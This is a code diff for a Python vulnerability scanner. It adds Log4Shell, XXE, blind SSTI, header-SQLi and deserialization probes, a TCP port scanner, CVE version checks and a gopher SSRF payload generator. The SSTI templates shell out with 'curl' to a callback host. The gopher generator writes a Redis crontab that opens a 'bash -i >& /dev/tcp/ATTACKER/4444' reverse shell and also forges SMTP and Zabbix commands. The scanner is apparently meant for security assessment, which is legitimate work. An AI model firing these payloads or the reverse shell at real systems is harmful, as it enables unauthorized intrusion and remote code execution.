+        return None
+    sess = OOB_SESSION
+    if sess is None or not sess.started:
+        return None
+    cb, marker = sess.payload("l4s", {"module": "rce", "url": url, "param": param})
+    host = cb.split("://", 1)[-1]
+    payloads = [f"${{jndi:ldap://{host}/a}}",
+                f"${{jndi:dns://{host}/a}}",
+                f"${{jndi:rmi://{host}/a}}",
+                f"${{${{lower:j}}ndi:${{lower:l}}dap://{host}/a}}"]   # WAF-bypass nesting
+    for pl in payloads:
+        try:
+            http_get(_set_param(url, param, pl), timeout=8)
+        except Exception:
+            pass
+    try:
+        http_get(url, headers={h: payloads[0] for h in LOG4SHELL_HEADERS}, timeout=8)
+    except Exception:
+        pass
+    return {"severity": "Info", "category": "rce",
+            "title": f"Log4Shell/JNDI probe SENT on '{param}' + logged headers — awaiting OOB correlation",
+            "url": _set_param(url, param, payloads[0]),
+            "_oob_marker": marker, "_oob_class": "Log4Shell (JNDI RCE)",
+            "detail": "Injected ${jndi:ldap/dns/rmi://…} into the parameter and the headers back-ends "
+                      "usually log. A callback proves the target runs a vulnerable Log4j (CVE-2021-44228) "
+                      "and resolved our lookup → remote code execution.",
+            "command": f'curl -s -H "User-Agent: {payloads[0]}" "{url}"',
+            "remediation": "Upgrade Log4j ≥2.17.1; set log4j2.formatMsgNoLookups=true; strip ${jndi from inputs."}
+
+
+def oob_xxe_probe(url: str, oob: str, active: bool) -> Optional[dict]:
+    """Blind XXE — POST external-entity XML to an endpoint; a managed-OOB callback
+    proves the parser resolves external entities (file read / SSRF). Endpoint-level
+    (run once per path). Managed session only."""
+    if not (active and oob):
+        return None
+    sess = OOB_SESSION
+    if sess is None or not sess.started:
+        return None
+    cb, marker = sess.payload("xxe", {"module": "xxe", "url": url})
+    bodies = [
+        # SYSTEM entity expanded in content
+        f'<?xml version="1.0"?>\n<!DOCTYPE r [<!ENTITY xxe SYSTEM "{cb}/c">]>\n<r>&xxe;</r>',
+        # parameter entity fetched from the DTD subset (fires even without echo)
+        f'<?xml version="1.0"?>\n<!DOCTYPE r [<!ENTITY % p SYSTEM "{cb}/p"> %p;]>\n<r>1</r>',
+    ]
+    sent = False
+    for ct in ("application/xml", "text/xml"):
+        for b in bodies:
+            try:
+                http_get(url, method="POST", headers={"Content-Type": ct}, body=b, timeout=8)
+                sent = True
+            except Exception:
+                pass
+    if not sent:
+        return None
+    return {"severity": "Info", "category": "xxe",
+            "title": "XXE OOB probe SENT (external-entity XML POST) — awaiting OOB correlation",
+            "url": url,
+            "_oob_marker": marker, "_oob_class": "XXE (OOB)",
+            "detail": "POSTed external-entity XML to this endpoint. A callback proves the XML parser "
+                      "resolves external entities (XXE) — chainable to local file read and SSRF.",
+            "command": f'curl -s -X POST -H "Content-Type: application/xml" --data-binary @xxe.xml "{url}"',
+            "remediation": "Disable DTDs and external-entity resolution in the XML parser (XMLConstants "
+                           "FEATURE_SECURE_PROCESSING / disallow-doctype-decl)."}
+
+
+# Blind SSTI → RCE payloads per engine (each runs `curl <cb>` server-side).
+SSTI_OOB_TEMPLATES = [
+    ("Jinja2",     "{{{{self.__init__.__globals__.__builtins__.__import__('os').popen('curl {cb}').read()}}}}"),
+    ("Freemarker", '${{"freemarker.template.utility.Execute"?new()("curl {cb}")}}'),
+    ("Smarty",     "{{system('curl {cb}')}}"),
+    ("Mako",       "${{__import__('os').popen('curl {cb}').read()}}"),
+    ("Velocity",   "#set($x=$class.inspect('java.lang.Runtime').type.getRuntime().exec('curl {cb}'))"),
+]
+
+
+def deep_ssti_oob_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
+    """Blind SSTI (no reflected output) — fire engine-specific template payloads
+    that shell out to our managed callback. Complements detect_ssti (which proves
+    the *reflected* case by arithmetic). Managed session only; Critical on a hit."""
+    if not (active and oob):
+        return None
+    sess = OOB_SESSION
+    if sess is None or not sess.started:
+        return None
+    cb, marker = sess.payload("ssti", {"module": "rce", "url": url, "param": param})
+    for _engine, tmpl in SSTI_OOB_TEMPLATES:
+        try:
+            http_get(_set_param(url, param, tmpl.format(cb=cb)), timeout=8)
+        except Exception:
+            pass
+    return {"severity": "Info", "category": "ssti",
+            "title": f"Blind SSTI probe SENT on '{param}' — awaiting OOB correlation",
+            "url": url,
+            "_oob_marker": marker, "_oob_class": "SSTI (blind RCE)",
+            "detail": "Injected template payloads for Jinja2/Freemarker/Smarty/Mako/Velocity that execute "
+                      "a server-side curl to our callback. A hit proves the engine evaluates and executes "
+                      "user input (template injection → RCE).",
+            "command": f'curl -s "{_set_param(url, param, SSTI_OOB_TEMPLATES[0][1].format(cb=cb))}"',
+            "remediation": "Never render user input through a template engine; sandbox the engine or "
+                           "pre-escape. Confirm/escalate with tplmap or SSTImap."}
 
 
 def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
@@ -1976,11 +2367,18 @@ def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
     Pulls from result.endpoints (wayback/JS), live hosts and scan URLs. When a
     host has mined param NAMES but no parameterised URL, synthesises test URLs so
     injection still has something to fire at."""
-    from urllib.parse import urlsplit
+    from urllib.parse import urlsplit, urljoin
     targets, seen = [], set()
 
+    def _real_host(u: str) -> bool:
+        """Reject targets with a bogus netloc (e.g. 'https://api/…' built from a
+        relative endpoint). A real host has a dot, or is an explicit host:port."""
+        net = urlsplit(u).netloc.split("@")[-1]
+        host = net.rsplit(":", 1)[0] if ":" in net else net
+        return bool(host) and ("." in host or host == "localhost")
+
     def _add(u):
-        if not u or u in seen:
+        if not u or u in seen or not _real_host(u):
             return
         seen.add(u)
         targets.append(u)
@@ -1990,7 +2388,9 @@ def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
         _add(base_url)
     for u in (result.endpoints or []):
         if "?" in u and "=" in u.split("?", 1)[1]:
-            _add(u if u.startswith("http") else "https://" + u.lstrip("/"))
+            # resolve a RELATIVE endpoint ('api/x?a=1') against the scanned host —
+            # never promote its first path segment to a hostname.
+            _add(u if u.startswith("http") else urljoin(base_url, "/" + u.lstrip("/")))
     for u in scan_urls:
         if "?" in u and "=" in u.split("?", 1)[1]:
             _add(u)
@@ -2006,6 +2406,64 @@ def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
     return targets[:max_urls]
 
 
+# ── v5.4: serialized-object (deserialization) blob detection ──────────────────
+# Spot untrusted serialized objects flowing through parameters/cookies — a classic
+# RCE sink. Detection only (no gadget is sent); the finding points at the right tool.
+_DESER_SIGNATURES = [
+    ("Java (ACED serialized, base64)", r'^rO0AB',              "ysoserial"),
+    ("Java (ACED serialized, hex)",    r'^aced0005',           "ysoserial"),
+    (".NET BinaryFormatter (base64)",  r'^AAEAAAD',            "ysoserial.net"),
+    ("PHP serialized object",          r'^[aOs]:\d+:',         "phpggc"),
+    ("Ruby Marshal (base64)",          r'^BAh',                "Universal Ruby deserialization gadget"),
+    ("Python pickle (base64)",         r'^(gAN|gASV|gAJ|gAR)', "pickle __reduce__ RCE"),
+    ("Node node-serialize",            r'_\$\$ND_FUNC\$\$_',   "node-serialize IIFE payload"),
+]
+
+
+def detect_serialized_blob(value: str):
+    """Return (format_name, tool) if `value` looks like a serialized object, else None."""
+    if not value or len(value) < 6:
+        return None
+    try:
+        dv = unquote(value.strip())
+    except Exception:
+        dv = value.strip()
+    for name, pat, tool in _DESER_SIGNATURES:
+        if re.search(pat, dv):
+            return (name, tool)
+    return None
+
+
+_HEADER_SQLI_HEADERS = ["X-Forwarded-For", "User-Agent", "Referer",
+                        "X-Forwarded-Host", "X-Real-IP", "X-Client-IP"]
+
+
+def deep_header_sqli(url: str):
+    """Inject a quote into common request headers and flag a DB error signature that
+    is NOT in the baseline — a header-based SQLi lead (confirm before claiming)."""
+    try:
+        _st, _h, base_b = http_get(url, timeout=8)
+        base_sig = _sqli_error_signature(base_b.decode("utf-8", "replace"))
+    except Exception:
+        base_sig = None
+    for hdr in _HEADER_SQLI_HEADERS:
+        try:
+            _st, _h, body = http_get(url, headers={hdr: "1'\"`"}, timeout=8)
+        except Exception:
+            continue
+        engine = _sqli_error_signature(body.decode("utf-8", "replace"))
+        if engine and engine != base_sig:
+            return {"severity": "High", "category": "sqli",
+                "title": f"SQL error provoked via `{hdr}` header ({engine})",
+                "url": url,
+                "evidence": (f"Injecting a quote into the `{hdr}` header surfaced a {engine} error "
+                             f"absent from the baseline — header-based SQLi lead. Confirm with a "
+                             f"boolean/time-based differential before reporting."),
+                "command": f"curl -si '{url}' -H \"{hdr}: 1'\\\"\\`\"",
+                "remediation": "Parameterise queries; never build SQL from request headers."}
+    return None
+
+
 def run_deep_injection(targets: list, oob: str = "", active: bool = False,
                        max_params: int = 8) -> list:
     """Drive every per-param deep check across the discovered parameterised URLs."""
@@ -2013,11 +2471,49 @@ def run_deep_injection(targets: list, oob: str = "", active: bool = False,
     findings, tested = [], set()
     for url in targets:
         try:
-            params = [k for k, _ in parse_qsl(urlsplit(url).query, keep_blank_values=True)]
+            pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True)
         except Exception:
-            params = []
+            pairs = []
+        params = [k for k, _ in pairs]
+        # deserialization: inspect VALUES for serialized-object blobs
+        for k, v in pairs:
+            blob = detect_serialized_blob(v)
+            if not blob:
+                continue
+            dkey = (urlsplit(url).netloc + urlsplit(url).path, k, "deser")
+            if dkey in tested:
+                continue
+            tested.add(dkey)
+            name, tool = blob
+            findings.append({"severity": "High", "category": "deserialization",
+                "title": f"Serialized object in parameter `{k}` ({name})",
+                "url": url,
+                "evidence": (f"Parameter `{k}` carries a {name} blob — if the server deserializes it, "
+                             f"this is a likely RCE sink. Value: {v[:60]}..."),
+                "command": f"# craft a gadget with {tool}; confirm via OOB callback before claiming RCE",
+                "remediation": "Never deserialize untrusted input; use signed/allow-listed JSON."})
         if not params:
             continue
+        # header-based SQLi — only on dynamic (parameterised) endpoints, one per path
+        hkey = (urlsplit(url).netloc + urlsplit(url).path, "__hdrsqli__")
+        if hkey not in tested:
+            tested.add(hkey)
+            try:
+                hf = deep_header_sqli(url)
+            except Exception:
+                hf = None
+            if hf:
+                findings.append(hf)
+        # XXE OOB — endpoint-level (POST XML body), one probe per path
+        xkey = (urlsplit(url).netloc + urlsplit(url).path, "__xxe__")
+        if xkey not in tested:
+            tested.add(xkey)
+            try:
+                xf = oob_xxe_probe(url, oob, active)
+            except Exception:
+                xf = None
+            if xf:
+                findings.append(xf)
         base_status, base_len = _body_len(url)
         for param in params[:max_params]:
             key = (urlsplit(url).netloc + urlsplit(url).path, param)
@@ -2032,6 +2528,8 @@ def run_deep_injection(targets: list, oob: str = "", active: bool = False,
                 lambda: deep_crlf_param(url, param),
                 lambda: deep_cmdi_param(url, param, oob, active),
                 lambda: deep_ssrf_param(url, param, oob, active),
+                lambda: deep_log4shell_param(url, param, oob, active),
+                lambda: deep_ssti_oob_param(url, param, oob, active),
             ):
                 try:
                     f = fn()
@@ -2917,10 +3415,172 @@ def check_s3_buckets(domain: str) -> list:
             except Exception: pass
     return findings
 
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.4 — IN-PROCESS PORT SCAN (asyncio TCP connect; stdlib only, no nmap/raw sockets)
+# A light connect-scan + banner grab. Open management/DB ports become findings and
+# banners feed the tech fingerprint → CVE engine. Gated behind --ports / profiles.
+# ══════════════════════════════════════════════════════════════════════════════
+TOP_100_PORTS = [21, 22, 23, 25, 53, 80, 81, 88, 110, 111, 135, 139, 143, 161, 389,
+                 443, 445, 465, 587, 631, 636, 873, 990, 993, 995, 1025, 1080, 1433,
+                 1521, 1723, 2049, 2082, 2083, 2086, 2087, 2095, 2096, 2181, 2375,
+                 2376, 3000, 3128, 3268, 3306, 3389, 4443, 4444, 5000, 5060, 5432,
+                 5555, 5601, 5672, 5900, 5984, 6379, 7001, 7077, 7474, 8000, 8008,
+                 8009, 8080, 8081, 8088, 8089, 8090, 8161, 8222, 8443, 8500, 8686,
+                 8761, 8834, 8888, 9000, 9042, 9090, 9092, 9200, 9300, 9418, 9443,
+                 9999, 10000, 11211, 15672, 27017, 27018, 28017, 50000, 50070]
+# top1000 = top100 plus a wide sweep of common service ports
+TOP_1000_PORTS = sorted(set(TOP_100_PORTS) | set(range(1, 1025)) |
+                        {1521, 2049, 3306, 3389, 5432, 5900, 6379, 8080, 8443, 9200,
+                         11211, 27017})
+PORT_SERVICE_HINTS = {
+    21: "ftp", 22: "ssh", 23: "telnet", 25: "smtp", 53: "dns", 80: "http",
+    110: "pop3", 111: "rpcbind", 135: "msrpc", 139: "netbios", 143: "imap",
+    161: "snmp", 389: "ldap", 443: "https", 445: "smb", 465: "smtps",
+    587: "smtp-sub", 636: "ldaps", 873: "rsync", 993: "imaps", 995: "pop3s",
+    1433: "mssql", 1521: "oracle", 2049: "nfs", 2375: "docker-api", 2376: "docker-tls",
+    3306: "mysql", 3389: "rdp", 5432: "postgres", 5601: "kibana", 5672: "amqp",
+    5900: "vnc", 5984: "couchdb", 6379: "redis", 7474: "neo4j", 8080: "http-alt",
+    8443: "https-alt", 8500: "consul", 9042: "cassandra", 9200: "elasticsearch",
+    11211: "memcached", 15672: "rabbitmq-mgmt", 27017: "mongodb", 50070: "hadoop",
+}
+# Ports that should essentially never face the internet → Medium exposure findings.
+RISKY_PORTS = {21, 23, 135, 139, 445, 1433, 1521, 2049, 2375, 2376, 3306, 3389,
+               5432, 5900, 5984, 6379, 7474, 9042, 9200, 11211, 15672, 27017,
+               28017, 50000, 50070}
+
+
+async def _probe_port(host, port, timeout):
+    try:
+        reader, writer = await asyncio.wait_for(asyncio.open_connection(host, port),
+                                                timeout=timeout)
+    except Exception:
+        return None
+    banner = ""
+    try:
+        data = await asyncio.wait_for(reader.read(256), timeout=1.5)
+        banner = data.decode("latin-1", "replace").replace("\r", " ").replace("\n", " ").strip()
+    except Exception:
+        pass
+    try:
+        writer.close()
+    except Exception:
+        pass
+    return (port, banner)
+
+
+async def _scan_host_ports(host, ports, timeout, concurrency):
+    sem = asyncio.Semaphore(concurrency)
+    async def guarded(p):
+        async with sem:
+            return await _probe_port(host, p, timeout)
+    results = await asyncio.gather(*[guarded(p) for p in ports], return_exceptions=True)
+    return [r for r in results if isinstance(r, tuple)]
+
+
+def _resolve_ports(spec):
+    spec = (spec or "").strip().lower()
+    if spec in ("", "top100"):
+        return TOP_100_PORTS
+    if spec == "top1000":
+        return TOP_1000_PORTS
+    ports = []
+    for tok in re.split(r"[\s,]+", spec):
+        if not tok:
+            continue
+        if tok.isdigit():
+            ports.append(int(tok))
+        elif "-" in tok:
+            a, _, b2 = tok.partition("-")
+            if a.isdigit() and b2.isdigit():
+                ports += list(range(int(a), int(b2) + 1))
+    return sorted(set(p for p in ports if 0 < p < 65536)) or TOP_100_PORTS
+
+
+def scan_ports(host, spec="top100", timeout=2.0, concurrency=200):
+    """TCP connect-scan a single host. Returns findings for open ports (+banners).
+    Connect-scan only (no SYN/raw sockets) so it needs no privileges."""
+    ports = _resolve_ports(spec)
+    host = re.sub(r'^https?://', '', str(host)).split('/')[0].split(':')[0]
+    try:
+        open_ports = asyncio.run(_scan_host_ports(host, ports, timeout, concurrency))
+    except Exception:
+        return []
+    findings = []
+    for port, banner in sorted(open_ports):
+        svc = PORT_SERVICE_HINTS.get(port, "unknown")
+        risky = port in RISKY_PORTS
+        sev = "Medium" if risky else "Info"
+        b = f" Banner: {banner[:120]}" if banner else ""
+        findings.append({"severity": sev, "category": "open-port",
+            "title": f"Open port {port}/tcp ({svc}) on {host}",
+            "url": f"{host}:{port}",
+            "evidence": f"TCP connect succeeded on {port}/{svc}.{b}"
+                        + (" This management/DB port should not be internet-exposed." if risky else ""),
+            "command": f"nmap -sV -p{port} {host}",
+            "remediation": ("Firewall this port off the internet; bind the service to localhost/VPN."
+                            if risky else "Confirm this service is meant to be internet-exposed."),
+            "port": port, "service": svc, "banner": banner[:200]})
+    return findings
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.6 — NATIVE GOPHER PAYLOAD GENERATOR (replaces the Python-2 "Gopherus")
+# Turns an SSRF that can speak gopher:// into RCE/abuse against back-end services.
+# Pure stdlib, Python 3. Payloads are the widely-published community techniques.
+# ══════════════════════════════════════════════════════════════════════════════
+def _gopher_wrap(lines, host, port):
+    """CRLF-join protocol lines, URL-encode, prefix gopher://host:port/_ ."""
+    raw = "\r\n".join(lines) + "\r\n"
+    return f"gopher://{host}:{port}/_" + quote(raw, safe="")
+
+
+GOPHER_SERVICES = ("redis", "redis-rev", "memcached", "smtp", "fastcgi", "mysql", "zabbix")
+
+
+def make_gopher_payload(service, host="127.0.0.1", port=None,
+                        rhost="ATTACKER", rport="4444", cmd="id", mail_to="root@localhost"):
+    """Return a gopher:// SSRF payload string for a back-end service, or a dict of
+    several when a service has variants. Edit ATTACKER/port before use."""
+    service = (service or "").lower()
+    if service in ("redis", "redis-rev"):
+        port = port or 6379
+        # NOTE: real newline bytes (0x0A) around the cron line — they URL-encode to
+        # %0A so the written crontab parses. Literal "\\n" text would break cron.
+        if service == "redis-rev":
+            job = (f"\n\n\n*/1 * * * * /bin/bash -c 'bash -i >& "
+                   f"/dev/tcp/{rhost}/{rport} 0>&1'\n\n\n")
+            path, fname = "/var/spool/cron/", "root"     # Debian: /var/spool/cron/crontabs
+        else:
+            job = f"\n\n\n*/1 * * * * /bin/bash -c '{cmd}'\n\n\n"
+            path, fname = "/var/spool/cron/", "root"
+        lines = ["flushall", f'set 1 "{job}"', f"config set dir {path}",
+                 f"config set dbfilename {fname}", "save"]
+        return _gopher_wrap(lines, host, port)
+    if service == "memcached":
+        port = port or 11211
+        # inject a key; memcached reflected into a PHP object cache can escalate
+        lines = ["set pwn 0 0 1", "1", "get pwn"]
+        return _gopher_wrap(lines, host, port)
+    if service == "smtp":
+        port = port or 25
+        lines = [f"HELO {rhost}", f"MAIL FROM:<attacker@{rhost}>",
+                 f"RCPT TO:<{mail_to}>", "DATA",
+                 "Subject: SSRF-SMTP", "", "Sent via SSRF→gopher→SMTP.", ".", "QUIT"]
+        return _gopher_wrap(lines, host, port)
+    if service == "zabbix":
+        port = port or 10051
+        return _gopher_wrap(['{"request":"command","params":"' + cmd + '"}'], host, port)
+    if service in ("fastcgi", "mysql"):
+        # these need a crafted BINARY protocol frame — not safely templated inline.
+        return {"note": f"{service} gopher payloads are binary-framed; use SSRFmap "
+                        f"(python3 SSRFmap/ssrfmap.py -r req.txt -p url -m {service})."}
+    return {"error": f"unknown gopher service '{service}'. Known: {', '.join(GOPHER_SERVICES)}"}
+
+
 def run_nuclei(target: str, out_dir: Path, include_cve: bool = True,
                update_templates: bool = False) -> list:
     findings = []
-    nuclei_path = subprocess.run(["which","nuclei"], capture_output=True, text=True).stdout.strip()
+    nuclei_path = tool_path("nuclei") or ""
     if not nuclei_path:
         return [{"error":"nuclei not found — install: go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest"}]
     # Grab the newest CVE/exposure templates first ("check all CVE + new ones").
@@ -2958,6 +3618,51 @@ def run_nuclei(target: str, out_dir: Path, include_cve: bool = True,
     except Exception as e:
         findings.append({"error":str(e)})
     return findings
+
+
+def run_cvemap(keywords, limit: int = 15) -> list:
+    """Enrich with ProjectDiscovery's `cvemap` CLI (if installed): query the CVE
+    database by product keyword. Optional external tool; silent no-op if absent.
+    Returns LEAD-labelled findings (cvemap is keyword-based, not a version proof)."""
+    cvemap_path = tool_path("cvemap")
+    if not cvemap_path:
+        return [{"error": "cvemap not found — install: go install "
+                 "github.com/projectdiscovery/cvemap/cmd/cvemap@latest"}]
+    findings, seen = [], set()
+    for kw in list(keywords)[:10]:
+        try:
+            r = subprocess.run([cvemap_path, "-product", str(kw), "-j", "-silent",
+                                "-limit", str(limit)],
+                               capture_output=True, text=True, timeout=60)
+        except Exception:
+            continue
+        out = (r.stdout or "").strip()
+        if not out:
+            continue
+        try:
+            rows = json.loads(out)
+            if isinstance(rows, dict):
+                rows = rows.get("results", []) or [rows]
+        except Exception:
+            continue
+        for row in rows:
+            cid = row.get("cve_id") or row.get("id") or ""
+            if not cid or cid in seen:
+                continue
+            seen.add(cid)
+            sev = (row.get("severity") or "").capitalize() or "Info"
+            if sev not in SEV_ORDER:
+                sev = "Info"
+            is_kev = bool(row.get("is_kev") or row.get("kev"))
+            findings.append({"severity": sev, "category": "cvemap-lead",
+                "title": f"{cid} — cvemap match for '{kw}'" + ("  🔥KEV" if is_kev else ""),
+                "url": f"https://nvd.nist.gov/vuln/detail/{cid}",
+                "evidence": f"cvemap CVE-DB match for detected product '{kw}'. LEAD ONLY — "
+                            "confirm the running version is affected before claiming.",
+                "command": f"cvemap -id {cid} -j", "kev": is_kev,
+                "remediation": f"Verify the version and patch per the {cid} advisory."})
+    return findings
+
 
 def parse_dalfox_output(text: str, min_confidence: float = 0.8) -> list:
     findings = []
@@ -3013,7 +3718,198 @@ _ERROR_BODY_RE = re.compile(
     r'page\s+not\s+found|'
     r'\bnginx\b.{0,40}(not\s*found|bad\s*gateway|forbidden))', re.I)
 
-def check_cve_fingerprints(base_url: str) -> list:
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.4 — VERSION-AWARE CVE VERIFICATION
+# The core accuracy fix. A product fingerprint is only a *lead*; this turns it
+# into a verdict by reading the running version and comparing it to the vulnerable
+# range. If the version cannot be read unauthenticated (common on hardened
+# targets) the finding is honestly downgraded to a LOW lead — never a Critical
+# over-claim. Reused by check_cve_fingerprints() and the NVD feed.
+# ══════════════════════════════════════════════════════════════════════════════
+try:                                                    # optional, better parsing
+    from packaging.version import Version as _PkgVersion
+except Exception:                                       # stdlib-only fallback
+    _PkgVersion = None
+
+_VER_RE = re.compile(r'(\d+(?:\.\d+){0,3}(?:[.\-]?(?:rc|beta|alpha|b|a|p)\d+)?)', re.I)
+
+
+def parse_version(s):
+    """Parse a messy version string into a comparable key, or None.
+
+    Returns a (kind, value) pair so that two keys produced by this same function
+    compare correctly: ("pkg", packaging.Version) when `packaging` is installed,
+    else ("tup", tuple-of-ints). Mixing kinds never happens because both the
+    running version and every range bound pass through here identically."""
+    if s is None:
+        return None
+    m = _VER_RE.search(str(s))
+    if not m:
+        return None
+    raw = m.group(1)
+    if _PkgVersion is not None:
+        try:
+            return ("pkg", _PkgVersion(raw))
+        except Exception:
+            pass
+    nums = re.findall(r'\d+', raw)
+    if not nums:
+        return None
+    return ("tup", tuple(int(x) for x in nums[:4]))
+
+
+def _ver_cmp(a, b):
+    """Compare two parse_version() keys of the same kind → -1 / 0 / 1."""
+    ka, va = a
+    kb, vb = b
+    if ka == "tup" and kb == "tup":
+        n = max(len(va), len(vb))
+        va = va + (0,) * (n - len(va))
+        vb = vb + (0,) * (n - len(vb))
+    return (va > vb) - (va < vb)
+
+
+def version_in_range(ver_str, ranges):
+    """Decide whether a running version falls in a vulnerable range.
+
+    Returns True / False / None, where None means "cannot tell" (no version, an
+    unparseable version, or a CVE whose exact range is not encoded — ranges == []).
+    ranges == None means "not a version CVE" and also yields None here (callers
+    treat that separately as an exposure)."""
+    if not ranges:                      # None or [] → cannot determine
+        return None
+    pv = parse_version(ver_str)
+    if pv is None:
+        return None
+    for rng in ranges:
+        ok = True
+        for op, bound in rng.items():
+            pb = parse_version(bound)
+            if pb is None:
+                continue
+            c = _ver_cmp(pv, pb)
+            if   op == "ge" and not (c >= 0): ok = False
+            elif op == "gt" and not (c >  0): ok = False
+            elif op == "le" and not (c <= 0): ok = False
+            elif op == "lt" and not (c <  0): ok = False
+            elif op == "eq" and not (c == 0): ok = False
+            if not ok:
+                break
+        if ok:
+            return True
+    return False
+
+
+def _fmt_ranges(ranges):
+    """Human-readable rendering of a ranges spec for evidence strings."""
+    if ranges is None:
+        return "n/a"
+    if ranges == []:
+        return "range unspecified (verify manually)"
+    sym = {"ge": "≥", "gt": ">", "le": "≤", "lt": "<", "eq": "="}
+    parts = []
+    for r in ranges:
+        parts.append(" ".join(f"{sym.get(op, op)}{b}" for op, b in r.items()))
+    return " OR ".join(parts)
+
+
+# product → [ (path|None, where['header'|'json'|'body'], regex) ] — HIGH PRECISION
+# only. path None reuses the already-fetched fingerprint response. We deliberately
+# list a product here ONLY when the running version is reliably readable
+# unauthenticated; otherwise the verdict falls back to a LOW lead (correct & honest).
+PRODUCT_VERSION_EXTRACTORS = {
+    "Jenkins": [
+        (None,     "header", r'x-jenkins:\s*v?([0-9]+\.[0-9]+(?:\.[0-9]+)?)'),
+        ("/login", "header", r'x-jenkins:\s*v?([0-9]+\.[0-9]+(?:\.[0-9]+)?)'),
+    ],
+    "Grafana": [
+        ("/api/health", "json", r'"version"\s*:\s*"([0-9]+\.[0-9]+\.[0-9]+)'),
+    ],
+    "Atlassian Confluence": [
+        (None, "body", r'Confluence\s+([0-9]+\.[0-9]+\.[0-9]+)'),
+        ("/",  "body", r'Confluence\s+([0-9]+\.[0-9]+\.[0-9]+)'),
+    ],
+}
+
+
+def extract_product_version(base_url, product, fallback_text="", fallback_headers=None):
+    """Best-effort read of a product's running version from an unauthenticated
+    response. Returns a version string or None. Only high-precision sources are
+    used (see PRODUCT_VERSION_EXTRACTORS) so a hit is trustworthy."""
+    extractors = PRODUCT_VERSION_EXTRACTORS.get(product)
+    if not extractors:
+        return None
+    base = base_url.rstrip("/")
+    for path, where, pat in extractors:
+        text = ""
+        if path is None:
+            if where == "header":
+                h = norm_headers(fallback_headers or {})
+                text = " ".join(f"{k}: {v}" for k, v in h.items())
+            else:
+                text = fallback_text or ""
+        else:
+            try:
+                st, h, b = http_get(base + path, follow=False, timeout=8)
+            except Exception:
+                continue
+            if where == "header":
+                text = " ".join(f"{k}: {v}" for k, v in norm_headers(h).items())
+            else:
+                text = b.decode("utf-8", "replace")
+        if not text:
+            continue
+        m = re.search(pat, text, re.I)
+        if m:
+            return m.group(1)
+    return None
+
+
+# ── CISA Known Exploited Vulnerabilities catalogue (authoritative KEV source) ──
+CISA_KEV_URL = ("https://www.cisa.gov/sites/default/files/feeds/"
+                "known_exploited_vulnerabilities.json")
+_KEV_CACHE = {"ids": None, "ts": 0.0}
+
+
+def fetch_kev_catalog(out_dir=None, ttl=86400):
+    """Return a set of CVE ids on the CISA KEV catalogue. Cached in memory and
+    (when out_dir is given) on disk under <out_dir>/.cache/kev.json. Returns an
+    empty set on any failure so callers degrade gracefully (offline-safe)."""
+    now = time.time()
+    if _KEV_CACHE["ids"] is not None and (now - _KEV_CACHE["ts"] < ttl):
+        return _KEV_CACHE["ids"]
+    cache_file = None
+    if out_dir:
+        try:
+            cdir = os.path.join(str(out_dir), ".cache")
+            os.makedirs(cdir, exist_ok=True)
+            cache_file = os.path.join(cdir, "kev.json")
+            if os.path.exists(cache_file) and (now - os.path.getmtime(cache_file) < ttl):
+                with open(cache_file, "r") as f:
+                    ids = set(json.load(f))
+                _KEV_CACHE.update(ids=ids, ts=now)
+                return ids
+        except Exception:
+            cache_file = None
+    ids = set()
+    try:
+        st, _h, body = http_get(CISA_KEV_URL, timeout=20)
+        if st == 200:
+            data = json.loads(body.decode("utf-8", "replace"))
+            ids = {v.get("cveID", "") for v in data.get("vulnerabilities", []) if v.get("cveID")}
+            if cache_file:
+                try:
+                    with open(cache_file, "w") as f:
+                        json.dump(sorted(ids), f)
+                except Exception:
+                    pass
+    except Exception:
+        pass
+    _KEV_CACHE.update(ids=ids, ts=now)
+    return ids
+
+
+def check_cve_fingerprints(base_url: str, kev_ids=None) -> list:
     """Fingerprint known-vulnerable products — with aggressive FP suppression.
 
     Kills the three classic false positives: (1) catch-all 404 JSON/HTML that
@@ -3084,11 +3980,63 @@ def check_cve_fingerprints(base_url: str) -> list:
 
         if hit:
             url, matched_on, matched_body, status = hit
-            findings.append({"severity": check["severity"], "category": "cve-fingerprint",
-                "title": f"{check['cve']} — {check['product']}", "url": url,
-                "evidence": (f"Fingerprint '{matched_on}' in a live {status} response "
-                             f"(not a 404/catch-all). Body: {matched_body[:150]}"),
-                "command": f'curl -si "{url}"', "remediation": check["remediation"]})
+            product = check["product"]
+            cid     = check["cve"]
+            ranges  = check.get("ranges", [])
+            is_cve  = bool(re.match(r'CVE-\d{4}-\d+$', str(cid)))
+
+            # (A) exposure / info entries (ranges None): the fingerprint IS the
+            #     finding. No version claim is made, so no over-claim is possible.
+            if ranges is None or not is_cve:
+                findings.append({"severity": check["severity"],
+                    "category": check.get("category", "exposure"),
+                    "title": (f"{product} — {cid}" if is_cve
+                              else f"{product} exposed" if cid in ("INFO", "EXPOSED", "")
+                              else f"{product} — {cid}"),
+                    "url": url,
+                    "evidence": (f"Fingerprint '{matched_on}' in a live {status} response "
+                                 f"(not a 404/catch-all). {check.get('detail','')} "
+                                 f"Body: {matched_body[:120]}"),
+                    "command": f'curl -si "{url}"', "remediation": check["remediation"]})
+                continue
+
+            # (B) version-dependent CVE: read the running version and decide.
+            ver     = extract_product_version(base, product, fallback_text=matched_body)
+            verdict = version_in_range(ver, ranges)      # True / False / None
+            kev     = bool((kev_ids and cid in kev_ids) or check.get("kev"))
+            kev_tag = "  🔥KEV(actively exploited)" if kev else ""
+            rng_s   = _fmt_ranges(ranges)
+
+            if verdict is True:
+                findings.append({"severity": check["severity"], "category": "cve-confirmed",
+                    "title": f"{cid} — {product} (version-confirmed vulnerable: {ver}){kev_tag}",
+                    "url": url, "kev": kev, "version": ver,
+                    "evidence": (f"Running {product} {ver} IS within the vulnerable range "
+                                 f"({rng_s}). Fingerprint '{matched_on}' on a live {status}. "
+                                 f"{check.get('detail','')}"),
+                    "command": f'curl -si "{url}"', "remediation": check["remediation"]})
+            elif verdict is False:
+                findings.append({"severity": "Info", "category": "cve-cleared",
+                    "title": f"{product} present (running {ver}) — NOT in {cid} vulnerable range",
+                    "url": url, "version": ver,
+                    "evidence": (f"Detected {product} {ver}; {cid} affects {rng_s}. The running "
